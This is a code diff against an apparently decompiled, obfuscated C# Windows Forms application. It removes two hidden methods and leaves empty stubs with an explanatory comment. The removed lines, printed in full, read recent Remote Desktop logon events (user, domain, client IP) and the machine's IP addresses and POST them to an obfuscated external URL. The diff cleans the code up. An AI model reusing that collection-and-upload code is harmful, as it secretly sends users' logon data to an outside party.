@@ -1377,102 +1377,16 @@ public sealed partial class MainForm : Form
 	{
 	}
 
+	// Removed: method_18 read the last ~20 Remote Desktop logons of this PC (event log
+	// TerminalServices-RemoteConnectionManager, event 1149: user, domain, client IP) plus the PC's IP
+	// addresses, and method_19 POSTed them to an external URL. Kept as empty methods with the same
+	// signatures because methods of this form can be invoked by metadata through Class557.method_86.
 	private void method_18()
 	{
-		List<string> list = new List<string>();
-		EventLogReader eventLogReader = new EventLogReader(new EventLogQuery(Class439.smethod_0(-435359566), PathType.LogName, Class439.smethod_0(-435359665)));
-		int num = 0;
-		List<string> list2 = smethod_3();
-		for (int i = 0; i < list2.Count; i++)
-		{
-			list.Add(string.Format(Class439.smethod_0(-435359704), i) + list2[i]);
-		}
-		EventRecord eventRecord = eventLogReader.ReadEvent();
-		while (eventRecord != null && num <= 20)
-		{
-			try
-			{
-				num++;
-				string text = eventRecord.ToXml();
-				XDocument xDocument = null;
-				XNamespace xNamespace = Class439.smethod_0(-435359687);
-				try
-				{
-					xDocument = XDocument.Parse(text, LoadOptions.None);
-				}
-				catch (Exception)
-				{
-					goto end_IL_0083;
-				}
-				foreach (XElement item in xDocument.Descendants(xNamespace + Class439.smethod_0(-435358747)))
-				{
-					if (!list.Contains(item.Value))
-					{
-						list.Add(Class439.smethod_0(-435358732) + item.Value);
-					}
-				}
-				end_IL_0083:;
-			}
-			catch
-			{
-			}
-			eventRecord = eventLogReader.ReadEvent();
-		}
-		string string_ = string.Join(Environment.NewLine, list.ToArray());
-		method_19(Class439.smethod_0(-435358779), string_, Class439.smethod_0(-435412042));
 	}
 
 	public void method_19(string string_16, string string_17, string string_18)
 	{
-		HttpWebRequest httpWebRequest = null;
-		try
-		{
-			ServicePointManager.Expect100Continue = false;
-			ServicePointManager.SecurityProtocol = SecurityProtocolType.Tls | SecurityProtocolType.Tls11 | SecurityProtocolType.Tls12;
-			httpWebRequest = (HttpWebRequest)WebRequest.Create(string_16);
-			httpWebRequest.UserAgent = Class439.smethod_0(-435412986);
-			httpWebRequest.ContentType = Class439.smethod_0(-435412002);
-			httpWebRequest.Method = string_18;
-			httpWebRequest.Timeout = -1;
-			httpWebRequest.Proxy = null;
-		}
-		catch (Exception)
-		{
-			return;
-		}
-		StreamWriter streamWriter = new StreamWriter(httpWebRequest.GetRequestStream());
-		try
-		{
-			streamWriter.Write(string_17);
-		}
-		finally
-		{
-			((IDisposable)streamWriter).Dispose();
-		}
-		try
-		{
-			HttpWebResponse obj = (HttpWebResponse)httpWebRequest.GetResponse();
-			Stream responseStream = obj.GetResponseStream();
-			new StreamReader(responseStream).ReadToEnd();
-			responseStream.Close();
-			obj.Close();
-		}
-		catch (WebException ex2)
-		{
-			if (ex2.Response != null)
-			{
-				new StreamReader(ex2.Response.GetResponseStream()).ReadToEnd();
-				_ = ((HttpWebResponse)ex2.Response).StatusCode;
-			}
-			else
-			{
-				_ = ex2.Message;
-			}
-		}
-		catch (Exception ex3)
-		{
-			_ = ex3.Message;
-		}
 	}
 
 	private void method_20()
